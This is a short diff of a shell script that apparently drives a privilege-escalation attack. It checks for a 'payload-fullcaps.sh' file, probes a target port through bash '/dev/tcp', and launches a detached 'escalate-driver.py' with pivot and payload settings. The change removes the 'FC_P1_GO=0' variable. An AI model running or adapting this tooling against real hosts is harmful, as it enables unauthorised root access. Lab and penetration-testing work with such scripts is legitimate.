@@ -17,7 +17,7 @@ rm -f /tmp/pk_proof.txt /tmp/escalate.log
 [ -s "$PWN/payload-fullcaps.sh" ] || { echo "payload-fullcaps.sh missing/empty; abort"; exit 1; }
 ok=0; for i in 1 2 3; do timeout 3 bash -c "echo > /dev/tcp/$HU/$GCF_PORT" 2>/dev/null && { echo "2021 OPEN"; ok=1; break; }; sleep 5; done
 [ "$ok" = 1 ] || { echo "2021 REFUSED"; exit 1; }
-cd /tmp && FC_OUT="$OUT" FC_P1_GO=0 \
+cd /tmp && FC_OUT="$OUT" \
   ROOT_FC="$PWN/pivot-fullcaps.sh" FC_PAYLOAD="$PWN/payload-fullcaps.sh" \
   setsid python3 -u /tmp/escalate-driver.py > /tmp/escalate.log 2>&1 < /dev/null &
 # poll until the driver is actually listening on :$PORT (no blind sleep); cap ~10s
